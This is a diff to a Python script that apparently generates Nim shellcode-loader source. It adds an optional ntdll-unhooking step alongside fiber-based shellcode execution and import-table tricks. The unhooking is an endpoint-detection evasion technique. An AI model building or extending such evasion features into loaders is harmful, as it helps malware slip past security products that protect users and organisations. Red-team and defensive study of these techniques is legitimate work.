@@ -48,6 +48,11 @@ def generate_main_function(evasion_options,encryption_options):
         main.extend([
             "  fiber_execute_shellcode()"
         ])
+    if evasion_options["unhooking"]:
+        main.extend([
+            "  var result = ntdllUnhook()",        
+            "  echo fmt \"unhook Ntdll: {bool(result)}\" "
+        ])
     if evasion_options["iat"] and not evasion_options["dll"]:
         main.extend([
             f"  let kernel32 = LoadLibraryA(\"kernel32.dll\")",
